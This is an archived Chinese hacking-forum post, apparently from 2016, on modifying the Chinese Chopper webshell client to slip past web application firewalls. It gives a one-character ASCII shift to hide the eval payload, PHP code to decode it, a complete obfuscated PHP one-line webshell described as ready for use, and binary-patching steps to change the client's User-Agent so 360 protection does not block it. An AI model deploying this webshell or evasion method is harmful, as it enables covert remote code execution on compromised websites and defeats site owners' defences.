@@ -1,0 +1,187 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>[元旦快乐]过大部分waf的菜刀</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>[元旦快乐]过大部分waf的菜刀</h1>
+
+<div class="meta">
+
+作者：AdminTony
+
+<br>
+
+发布时间：2016-12-31 02:06:33
+
+<br>
+
+浏览：8080
+
+&nbsp;&nbsp;
+
+评论：48
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">[元旦快乐]过大部分waf的菜刀</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2016-12-31 02:06:33</span>
+<span class="meta_comments"><a href="articles-37535.html#comments">48</a></span>
+                        <span class="meta_author"><a href="members-profile-7752.html" title="AdminTony" rel="author" class="article-meta-data"><i class="fa fa-user"></i>AdminTony</a></span>
+                        <span class="meta_eyes">8080</span>
+                        <span class="meta_thumbs_up">5</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+<font color="Red"><font size="5">明天就是元旦了，在这里祝各位道友新年快乐，特送上元旦贺礼一份！多谢7哥（@7kbStorm）、<a href="https://www.t00ls.com/space-uid-7649.html" target="_blank"><span style="color:#ED7E13">@接地气</span></a>、@0xShin的帮忙。</font></font><br>
+自求助帖：<a href="https://www.t00ls.com/thread-37428-1-1.html" target="_blank">https://www.t00ls.com/thread-37428-1-1.html</a>发布以后，该贴一直在本周热门榜第一位，直到“T00ls第四届（2016）年度人物风云榜 会员投票”开贴一天后才位居第二，说明好多人关注这个帖子。5楼也附上了一款过waf菜刀.后来研究过后有了一个过大部分waf 的方法。<br>
+思路：PHP版，发送的数据为：<div id="code0"><pre><code>密码=@eval(base64_decode($_POST[z0]));&amp;z0=base64值</code></pre></div>waf检测的时候不会把base64加密的数据解码来匹配正则，也就是说waf只匹配：@eval(base64_decode($_POST[z0]));<br>
+那我们把@eval(base64_decode($_POST[z0]));用凯撒密码加密方式来进行加密，在shell里进行解密，这样就可以绕过大部分waf了。<br>
+<br>
+菜刀还是求助帖中5楼提供的刀，用C32打开，然后搜索@eval(base64_decode($_POST[z0])); ，并替换为：Afwbm)cbtf75`efdpef)%`QPTU\{1^**&lt;&nbsp; &nbsp;&nbsp;&nbsp;（Afwbm)cbtf75`efdpef)%`QPTU\{1^**&lt;为@eval(base64_decode($_POST[z0])); 按照ascii码顺序表移动一位后的结果。）<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1612/1612310135ce00dda3d7891052.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1612/1612310135ce00dda3d7891052.png" class="size-full visible animated" width="480px"></a></div><br>
+PS:这里不用base64加密的原因在于加密后的数据长度和原数据长度不相等，修改较麻烦。<br>
+OK，然后保存一下，然后运行程序，抓取数据包发现：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1612/1612310137a0aaedcaf1af458a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1612/1612310137a0aaedcaf1af458a.png" class="size-full visible animated" width="480px"></a></div><br>
+的确已经修改完成。<br>
+然后在shell中添加代码：<div id="code1"><pre><code>$arr = stripcslashes($_POST[x]);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; for($i=0;$i&lt;strlen($arr);$i++){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $arr[$i]=chr(ord($arr[$i])-1);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }</code></pre></div>只需加上把post来的数据进行解码的就行，这样你可以直接把坛子里面的免杀马儿拿过来加一段代码就可以用了。其实还是很方便的，也不怕菜刀有后门，因为普通菜刀连不上。<br>
+比如：<a href="https://www.t00ls.com/viewthread.php?tid=37191" target="_blank">https://www.t00ls.com/viewthread.php?tid=37191</a> 此贴中的一句话拿来做下修改：<div id="code2"><pre><code>&lt;?php <br>
+$a=md5('ssss');<br>
+echo $a.'';<br>
+$b=substr($a,2,2)+37;<br>
+$s=$b+18;<br>
+$e=substr($a,-7,1);<br>
+$r=$s-1;<br>
+$t=$r+2;<br>
+$z=chr($b).chr($s).chr($s).$e.chr($r).chr($t);<br>
+$arr = stripcslashes($_POST['sx']);<br>
+for($i=0;$i&lt;strlen($arr);$i++){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $arr[$i]=chr(ord($arr[$i])-1);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+$z($arr);<br>
+?&gt;</code></pre></div>即可直接投入使用。<br>
+<br>
+到这里还没有结束，因为这款菜刀比较老，是2011/11/16版的，UA头也是容易被拦截的，测试360网站卫士就拦截它，所以还要进行修改UA头，坛子里面有贴子：<br>
+<a href="https://www.t00ls.com/viewthread.php?tid=22812" target="_blank">https://www.t00ls.com/viewthread.php?tid=22812</a><br>
+照葫芦画瓢即可，但是这里要强调一点，也是自己遇到的一个坑点，由于改后的UA比原本的UA长，因此我们需要在程序领空的其他空白地方进行修改，免得覆盖程序代码，用C32修改以后：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1612/16123101455c85a1d666ac13cf.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1612/16123101455c85a1d666ac13cf.png" class="size-full visible animated" width="480px"></a></div><br>
+这里看到C32里面显示的是文件偏移地址，而OD显示的是内存偏移地址，那两者该如何换算呢？<br>
+百度一下，有两种常用法子：<br>
+1.虚拟地址 = 基地址 + 相对虚拟地址&nbsp; &nbsp;&nbsp;&nbsp;PS:没看懂<br>
+2.偏移量转换器 ，下载了一个转化发现：00000A70给转化成了A70，这也不对呀。。<br>
+<br>
+问了别人一下：某友跟我讲要用一个星期去学习PE结构，不懂PE结构没法跟我说，但是：后来我发现，在OD可以直接搜索文件偏移地址：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1612/1612310152fbd7a54e40b92df7.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1612/1612310152fbd7a54e40b92df7.png" class="size-full visible animated" width="449px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1612/16123101529c6cea982f37f4b9.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1612/16123101529c6cea982f37f4b9.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1612/1612310152fcf6f1a533eddff4.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1612/1612310152fcf6f1a533eddff4.png" class="size-full visible animated" width="480px"></a></div><br>
+然后调到原来UA的压栈地址，修改为新UA的内存地址，再保存：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1612/161231015581a330e7d21097d6.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1612/161231015581a330e7d21097d6.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+成品下载：<br>
+<br>
+TCV=0<br>
+<br>
+只对php进行修改了，asp没搞懂，菜刀连接asp发送的数据包里面有多个Execute以及某些数据是%s代替的，因此，未对asp以及其他做修改，各位牛自己发挥吧。</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/77/52_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-7752.html"><span>AdminTony</span></a><span class="posts">65篇文章</span><span class="posts">1095篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
